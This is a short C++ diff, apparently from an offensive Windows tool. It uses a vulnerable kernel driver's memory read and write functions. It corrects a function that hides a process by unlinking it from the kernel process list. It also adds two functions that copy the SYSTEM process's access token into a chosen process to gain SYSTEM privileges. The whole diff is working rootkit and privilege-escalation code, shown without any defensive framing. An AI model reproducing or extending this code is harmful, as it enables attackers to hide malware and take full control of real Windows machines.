@@ -45,5 +45,25 @@ void hideprocessbypid(VulnerableDriver& driver, UINT64 pid) {
     // walk the forwards and patch
     // forward patch should be the same
     driver.Write(forward+0x8, backward);
-    driver.Write(backward-0x8, forward);
+    driver.Write(backward, forward);
+}
+
+
+void tokenupgrader(VulnerableDriver& driver, UINT64 pid) {
+    UINT64 processtoupgrade = getprocessbypid(driver, pid);
+
+    UINT64 systemeprocess = getprocessbypid(driver, 4);
+
+    UINT64 systemtoken;
+    driver.Read(&systemtoken, systemeprocess + 0x248, 0x8);
+
+    driver.Write(processtoupgrade + 0x248, systemtoken);
+    //this should work
+}
+
+void tokenupgradebyaddr(VulnerableDriver& driver, UINT64 addr) {
+    UINT64 systemeprocess = getprocessbypid(driver, 4);
+    UINT64 systemtoken;
+    driver.Read(&systemtoken, systemeprocess + 0x248, 0x8);
+    driver.Write(addr + 0x248, systemtoken);
 }
